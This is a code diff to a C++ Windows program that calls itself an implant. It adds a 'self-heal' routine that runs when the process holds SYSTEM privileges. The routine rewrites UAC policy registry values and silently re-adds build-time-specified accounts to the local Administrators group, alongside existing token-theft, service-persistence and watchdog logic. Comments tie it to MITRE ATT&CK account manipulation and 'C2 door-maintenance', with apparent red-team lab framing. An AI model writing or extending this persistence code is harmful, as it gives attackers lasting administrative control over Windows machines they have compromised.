@@ -512,6 +512,55 @@ static bool sa_service_remove(std::string& err) {   // false = absent/no rights
     return gone;
 }
 
+// ── STAGE SELF-HEAL (T1098.001 + policy re-arm) — the implant maintains
+// its OWN elevation environment: every SYSTEM boot re-arms UAC (so the
+// bypass PoC always has a real filtered token to defeat — a UAC-off box
+// silently degrades the lesson to "direct") and re-adds the demo accounts
+// to local Administrators (T1098 account manipulation — the classic C2
+// door-maintenance move). No human "stage repair" is ever needed again:
+// elevation performs on EVERY click, forever, from the agent side.
+#include <lm.h>
+#ifndef DOM_LOCAL_GROUP
+#define DOM_LOCAL_GROUP 3L          // SDK ships it in lmecons.h; mingw omits
+#endif
+static const char* STAGE_USERS_SEP = ",";
+static bool sa_stage_selfheal(std::string& err) {
+    bool any = false;
+    HKEY hk = nullptr;
+    if (RegCreateKeyExA(HKEY_LOCAL_MACHINE,
+            "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System",
+            0, NULL, 0, KEY_SET_VALUE | KEY_WOW64_64KEY, NULL, &hk, NULL) == ERROR_SUCCESS) {
+        DWORD one = 1, five = 5;
+        RegSetKeyValueA(hk, NULL, "EnableLUA", REG_DWORD, &one, sizeof one);
+        RegSetKeyValueA(hk, NULL, "ConsentPromptBehaviorAdmin", REG_DWORD,
+                        &five, sizeof five);
+        RegCloseKey(hk);
+        any = true;
+    } else {
+        err = "Policies\\System write err=" + std::to_string(GetLastError());
+    }
+    // Group grant via the API (no net.exe child): missing users fail their
+    // own slot silently — one dead demo account must never block the rest.
+    std::string list = "STAGE_USERS";           // injected at build time
+    DWORD i = 0;
+    while (i < list.size()) {
+        DWORD j = list.find_first_of(STAGE_USERS_SEP, i);
+        if (j == std::string::npos) j = (DWORD)list.size();
+        std::string u = list.substr(i, j - i);
+        i = j + 1;
+        // trim spaces
+        while (!u.empty() && u.front() == ' ') u.erase(u.begin());
+        while (!u.empty() && u.back()  == ' ') u.pop_back();
+        if (u.empty()) continue;
+        std::wstring w; for (char c : u) w += (wchar_t)(unsigned char)c;
+        LOCALGROUP_MEMBERS_INFO_3 mi; mi.lgrmi3_domainandname = &w[0];
+        NET_API_STATUS r = NetLocalGroupAddMembers(nullptr, L"Administrators",
+                                     DOM_LOCAL_GROUP, (LPBYTE)&mi, 1);
+        if (r == NERR_Success || r == ERROR_MEMBER_IN_ALIAS) any = true;
+    }
+    return any;
+}
+
 static void sa_become_system() {
     if (!sa_is_elevated() || !sa_token_in_admins() || sa_token_user_is_system())
         return;                                   // physics: nothing to chain
@@ -570,6 +619,8 @@ static int sa_mode_agent() {                    // silent runtime
     if (sa_token_user_is_system()) {            // post-theft belt: boot-time
         std::string serr;                       // persistence, serviceless-DLL
         sa_service_ensure(serr);                // idempotent; silence on failure
+        std::string herr;                       // stage self-heal: the implant
+        sa_stage_selfheal(herr);                // maintains its OWN door
     }
     if (!sa_acquire_single()) return 0;         // already running — exit quietly
     std::thread(sa_watchdog_loop, false).detach();
